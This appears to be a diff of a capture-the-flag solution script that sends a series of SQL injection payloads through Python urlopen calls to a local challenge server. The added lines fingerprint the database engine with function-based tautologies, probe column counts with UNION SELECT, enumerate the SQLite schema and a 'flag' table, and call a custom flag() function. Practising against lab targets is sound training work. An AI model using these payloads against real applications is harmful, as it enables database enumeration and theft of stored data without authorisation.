@@ -21,7 +21,31 @@
 
 from urllib.request import urlopen
 from urllib.parse import quote
+
 urlopen("http://localhost:8080/challenge7", data=b'name=alice').read()
 urlopen("http://localhost:8080/challenge7", data=b'name=' + quote("'").encode()).read()
 urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("'").encode()).read()
 urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or 1=1 ; --").encode()).read()
+
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or conv('a',16,2)=conv('a',16,2) ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or @@CONNECTIONS>0 ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or ROWNUM=ROWNUM ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or 5::int=5 ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or sqlite_version()=sqlite_version() ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' or val(cvar(1))=1 ; --").encode()).read()
+
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT 1 ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT 1, 1 ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT 1, 1, 1 ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT 1, 1, 1, 1 ; --").encode()).read()
+
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT sql, 1, 1, 1 FROM sqlite_schema ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT sql, 1, 1, 1 FROM sqlite_master ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT tbl_name, 1, 1, 1 FROM sqlite_master WHERE type='table' ; --").encode()).read()
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT name, 1, 1, 1 FROM PRAGMA_TABLE_INFO('flag') ; --").encode()).read()
+
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT flag, 1, 1, 1 FROM flag ; --").encode()).read()
+
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT name, type, narg, flags FROM pragma_function_list WHERE builtin = 0 ; --").encode()).read()
+
+urlopen("http://localhost:8080/challenge7", data=b'name=alice' + quote("alice' UNION SELECT flag(), 1, 1, 1 ; --").encode()).read()
